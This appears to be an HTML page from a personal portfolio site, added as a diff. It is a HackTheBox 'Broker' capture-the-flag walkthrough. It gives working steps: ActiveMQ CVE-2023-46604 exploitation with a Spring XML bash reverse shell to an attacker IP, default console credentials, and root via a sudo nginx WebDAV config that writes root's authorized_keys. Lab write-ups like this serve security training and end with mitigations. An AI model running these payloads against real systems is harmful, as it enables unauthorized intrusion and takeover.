@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Broker">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Easy">
+    <meta name="machine-date" content="2026-08-30">
+    <meta name="machine-tags" content="nmap, activemq, cve-2023-46604, openwire, rce, sudo, nginx, webdav">
+    <meta name="machine-description" content="Apache ActiveMQ 5.15.15 is vulnerable to CVE-2023-46604 RCE; sudo rights on nginx let us serve and write the whole filesystem as root.">
+    <title>exo-exe // Broker</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Broker</h1>
+                    <p class="post-subtitle">Unauthenticated ActiveMQ RCE, then sudo nginx with a root WebDAV server</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 30th August 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-easy">Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, activemq, cve-2023-46604, openwire, rce, sudo, nginx, webdav</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>Most of the open ports were transports of one Apache ActiveMQ broker, and the web console (weak creds) confirmed version 5.15.15. <b>CVE-2023-46604</b> against the OpenWire port made the broker load a Spring XML from our server and run a reverse shell as <code>activemq</code>. That user could run <code>nginx</code> as root with sudo. A custom config running workers as root, serving <code>/</code> with WebDAV <code>PUT</code>, let us write our SSH key into root's <code>authorized_keys</code>.</p>
+                    <h2>Enumeration</h2>
+                    <p>A full TCP scan shows a lot of open ports:</p>
+                    <pre><code>nmap -sT -sV -sC -p- -T4 10.129.230.87 -oA Broker
+</code></pre>
+                    <table>
+                    <thead>
+                    <tr>
+                    <th>Port</th>
+                    <th>Service</th>
+                    <th>Version</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td>22/tcp</td>
+                    <td>SSH</td>
+                    <td>OpenSSH 8.9p1</td>
+                    </tr>
+                    <tr>
+                    <td>80/tcp</td>
+                    <td>HTTP</td>
+                    <td>nginx 1.18.0</td>
+                    </tr>
+                    <tr>
+                    <td>1883/tcp</td>
+                    <td>MQTT</td>
+                    <td>ActiveMQ transport</td>
+                    </tr>
+                    <tr>
+                    <td>5672/tcp</td>
+                    <td>AMQP</td>
+                    <td>ActiveMQ transport</td>
+                    </tr>
+                    <tr>
+                    <td>8161/tcp</td>
+                    <td>HTTP</td>
+                    <td>Jetty 9.4.39</td>
+                    </tr>
+                    <tr>
+                    <td>33153/tcp</td>
+                    <td>tcpwrapped</td>
+                    <td>Unknown</td>
+                    </tr>
+                    <tr>
+                    <td>61613/tcp</td>
+                    <td>STOMP</td>
+                    <td>ActiveMQ transport</td>
+                    </tr>
+                    <tr>
+                    <td>61614/tcp</td>
+                    <td>HTTP</td>
+                    <td>Jetty 9.4.39</td>
+                    </tr>
+                    <tr>
+                    <td>61616/tcp</td>
+                    <td>ActiveMQ OpenWire</td>
+                    <td>Apache ActiveMQ 5.15.15</td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <p>Most of these aren't separate applications. MQTT, AMQP, STOMP, WebSocket and OpenWire are all transports exposed by one <strong>Apache ActiveMQ</strong> message broker:</p>
+                    <pre><code>1883   → MQTT
+5672   → AMQP
+61613  → STOMP
+61614  → ActiveMQ / WebSocket-related HTTP
+61616  → ActiveMQ OpenWire
+8161   → ActiveMQ Web Console
+</code></pre>
+                    <p>The most useful detail is the exact version on 61616, <strong>Apache ActiveMQ 5.15.15</strong>.</p>
+                    <h3>ActiveMQ web console</h3>
+                    <p>Port 8161 is the ActiveMQ management console. It asks for basic auth, and the default <code>admin:admin</code> works, as does the weak pair <code>user:user</code>. Once logged in, the console confirms the broker details:</p>
+                    <table>
+                    <thead>
+                    <tr>
+                    <th>Property</th>
+                    <th>Value</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td>Name</td>
+                    <td><code>localhost</code></td>
+                    </tr>
+                    <tr>
+                    <td>Version</td>
+                    <td><strong>5.15.15</strong></td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <h2>Foothold</h2>
+                    <h3>CVE-2023-46604</h3>
+                    <p>Researching ActiveMQ 5.15.15 leads to <strong>CVE-2023-46604</strong>, a CVSS 10.0 unauthenticated remote code execution bug. It sits in how the broker handles OpenWire messages. A crafted message makes the broker instantiate a class of our choosing while it processes an exception. Using Spring's <code>ClassPathXmlApplicationContext</code>, we can make it load an XML config from our own web server, and that XML can run commands.</p>
+                    <p>The console credentials helped confirm the version, but the RCE itself is against the OpenWire port, 61616, and needs no authentication.</p>
+                    <p>We use the PoC from <code>rootsecdev/CVE-2023-46604</code>. Its <code>poc-linux.xml</code> defines a Spring bean that runs a command through <code>ProcessBuilder</code>. We edit the command to be a bash reverse shell back to us:</p>
+                    <pre><code>&lt;bean id=&quot;pb&quot; class=&quot;java.lang.ProcessBuilder&quot; init-method=&quot;start&quot;&gt;
+    &lt;constructor-arg&gt;
+        &lt;list&gt;
+            &lt;value&gt;bash&lt;/value&gt;
+            &lt;value&gt;-c&lt;/value&gt;
+            &lt;value&gt;bash -i &amp;gt;&amp;amp; /dev/tcp/[ATTACKER IP]/9001 0&amp;gt;&amp;amp;1&lt;/value&gt;
+        &lt;/list&gt;
+    &lt;/constructor-arg&gt;
+&lt;/bean&gt;
+</code></pre>
+                    <p>We serve the XML, start a listener, and run the exploit against 61616:</p>
+                    <pre><code>python3 -m http.server 8001
+nc -lvnp 9001
+go run main.go -i 10.129.230.87 -p 61616 -u http://[ATTACKER IP]:8001/poc-linux.xml
+</code></pre>
+                    <p>The broker fetches our XML and runs it, and the listener catches a shell.</p>
+                    <h3>Shell stabilisation</h3>
+                    <pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+# Ctrl+Z
+stty raw -echo; fg
+export TERM=xterm-256color
+</code></pre>
+                    <p>We're running as the <code>activemq</code> user, which has the user flag in its home directory:</p>
+                    <pre><code>whoami
+activemq
+id
+uid=1000(activemq) gid=1000(activemq) groups=1000(activemq)
+hostname
+broker
+cat /etc/os-release
+PRETTY_NAME=&quot;Ubuntu 22.04.3 LTS&quot;
+</code></pre>
+                    <h2>Privilege Escalation</h2>
+                    <h3>Enumeration</h3>
+                    <p>SUID binaries and capabilities are all standard, but <code>sudo -l</code> gives the way up:</p>
+                    <pre><code>sudo -l
+User activemq may run the following commands on broker:
+    (ALL : ALL) NOPASSWD: /usr/sbin/nginx
+</code></pre>
+                    <p>We can run nginx as root with any arguments. There's no GTFOBins entry for it, but nginx takes a <code>-c</code> option for a custom config file, and the config controls which user the workers run as and what they serve.</p>
+                    <h3>Malicious nginx config</h3>
+                    <p>We write a config that runs the workers as <strong>root</strong>, serves the whole filesystem from <code>/</code> on a new port, and enables WebDAV <code>PUT</code> so we can upload files:</p>
+                    <pre><code>cat &lt;&lt; EOF &gt; /tmp/pwn.conf
+user root;
+worker_processes 4;
+pid /tmp/nginx.pid;
+events {
+    worker_connections 768;
+}
+http {
+    server {
+        listen 1337;
+        root /;
+        autoindex on;
+        dav_methods PUT;
+    }
+}
+EOF
+sudo /usr/sbin/nginx -c /tmp/pwn.conf
+</code></pre>
+                    <p><code>ss -tlnp</code> confirms the new server on 1337. Because the workers are root, it can read anything, and with <code>PUT</code> it can write anywhere.</p>
+                    <h3>Writing root's authorized_keys</h3>
+                    <p>Still on the box as activemq, we generate an SSH key pair and use <code>PUT</code> to write the public key into root's <code>authorized_keys</code>:</p>
+                    <pre><code>ssh-keygen -f /tmp/broker -N ''
+curl -X PUT http://localhost:1337/root/.ssh/authorized_keys -d &quot;$(cat /tmp/broker.pub)&quot;
+</code></pre>
+                    <p>Then SSH in as root with the private key:</p>
+                    <pre><code>ssh -i /tmp/broker root@localhost
+</code></pre>
+                    <p>That gives a full root shell, and the flag is in <code>/root/root.txt</code>.</p>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Exact version information made this box. <code>61616 open</code> on its own isn't much, but <code>ActiveMQ 5.15.15</code> leads straight to a CVE. Many unusual ports can all be one application. And a sudo rule on a binary with no GTFOBins entry can still be abused if its config file controls what it does.</p>
+                    <ul>
+                        <li>Upgrade ActiveMQ to a patched release (5.15.16+ / 5.16.7+ / 5.17.6+ / 5.18.3+) and firewall 61616.</li>
+                        <li>Change default/weak web console credentials.</li>
+                        <li>Never grant sudo on a server binary that accepts an arbitrary config file.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
